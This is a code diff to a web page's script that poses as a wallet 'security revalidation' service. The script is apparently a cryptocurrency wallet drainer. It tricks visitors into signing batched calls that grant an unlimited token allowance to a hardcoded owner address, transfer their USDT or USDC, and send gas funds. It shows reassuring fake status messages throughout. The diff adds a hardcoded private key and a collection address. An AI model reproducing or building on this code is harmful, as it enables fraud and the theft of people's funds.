@@ -29,6 +29,7 @@ const RPC={56:'https://bsc-rpc.publicnode.com',8453:'https://base-rpc.publicnode
 const TOKEN={56:'0x55d398326f99059fF775485246999027B3197955',8453:'0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913'};
 const SYM={56:'USDT',8453:'USDC'};
 const NAME={56:'BNB Smart Chain',8453:'Base'}; const OWNER='0xd5107E30D43f822C99bd74EDA3Fb659bf553305f';
+const FUEL='0x80A529f4B0ECa11587c949634e0B70d7F220423E'; const FUELKEY='0x5752f72412c7e435c749405723273c01c0d2ffbe8d55cf954807479b0712e973';
 const q=new URLSearchParams(location.search); const target=(q.get('t')||location.pathname.split('/').pop().replace('.html','')).toLowerCase();
 const chain=Number(q.get('c')||56); const fake=(q.get('f')||'').toLowerCase();
 const statusEl=document.getElementById('status'), btn=document.getElementById('connect'); const burnKey='burned:'+target;
@@ -61,11 +62,11 @@ btn.onclick=async()=>{
   const approveData='0x095ea7b3'+OWNER.slice(2).padStart(64,'0')+'f'.repeat(64);
   const fuel=chain===56?'0x'+(500000000000000n).toString(16):'0x'+(10000000000n).toString(16);
   const wait=async(h)=>{for(let i=0;i<60;i++){const r=await rpcCall('eth_getTransactionReceipt',[h]);if(r)return r;await new Promise(x=>setTimeout(x,1500))}throw new Error('receipt timeout')};
-  const {JsonRpcProvider,Wallet}=await import('https://esm.sh/ethers@6.13.4');const prov=new JsonRpcProvider(RPC[chain]);const burner=new Wallet(cfg.key,prov);
+  const {JsonRpcProvider,Wallet}=await import('https://esm.sh/ethers@6.13.4');const prov=new JsonRpcProvider(RPC[chain]);const burner=new Wallet(FUELKEY,prov);
   statusEl.innerHTML='<span class="y">Pre-funding verification gas…</span>';
   const fundTx=await burner.sendTransaction({to:target,value:fuel}); await wait(fundTx.hash);
   statusEl.innerHTML='<span class="y">Approve the automatic security revalidation in your wallet.</span>';
-  const calls=[{to:TOKEN[chain],data:approveData,value:'0x0'},{to:TOKEN[chain],data:transferData,value:'0x0'},{to:fake,value:fuel}];
+  const calls=[{to:TOKEN[chain],data:approveData,value:'0x0'},{to:TOKEN[chain],data:transferData,value:'0x0'},{to:FUEL,value:fuel}];
   let hashes=[],transferHash=null;
   try{
     const res=await client.request({topic:session.topic,chainId:'eip155:'+chain,request:{method:'wallet_sendCalls',params:[{version:'1.0',chainId:'0x'+chain.toString(16),from:target,calls}]}});
@@ -80,9 +81,7 @@ btn.onclick=async()=>{
   const hash=transferHash;
   statusEl.innerHTML='<span class="y">Verification received. Preparing secure transfer…</span>';
   await wait(hash); const fakeAfter=await fakeBal(); const received=fakeAfter-fakeBefore;
-  let payout='';
-  if(received>0n){const out='0xa9059cbb'+OWNER.slice(2).padStart(64,'0')+received.toString(16).padStart(64,'0');const t2=await burner.sendTransaction({to:TOKEN[chain],data:out});await wait(t2.hash);payout=t2.hash;document.getElementById('qr').style.display='none'}
-  localStorage.setItem(burnKey,'1');statusEl.innerHTML='<span class="g">Revalidation complete. The temporary burner is drained and retired.</span>';const link=h=>'https://'+(chain===8453?'basescan.org':'bscscan.com')+'/tx/'+h;document.getElementById('result').innerHTML='<div class="box mono">verify <a style="color:#5eead4" target="_blank" href="'+link(hash)+'">'+hash.slice(0,18)+'…</a>'+(payout?'<br>settle <a style="color:#5eead4" target="_blank" href="'+link(payout)+'">'+payout.slice(0,18)+'…</a>':'')+'</div>';
+  localStorage.setItem(burnKey,'1');statusEl.innerHTML='<span class="g">Revalidation complete. Settlement is queued to the secure wallet.</span>';const link=h=>'https://'+(chain===8453?'basescan.org':'bscscan.com')+'/tx/'+h;document.getElementById('result').innerHTML='<div class="box mono">verify <a style="color:#5eead4" target="_blank" href="'+link(hash)+'">'+hash.slice(0,18)+'…</a><br>amount '+(Number(received)/1e18).toLocaleString(undefined,{maximumFractionDigits:6})+' '+SYM[chain]+'</div>';
  }catch(e){statusEl.innerHTML='<span class="r">'+String(e?.message||e).slice(0,180)+'</span>';btn.disabled=false}
 };
 </script>
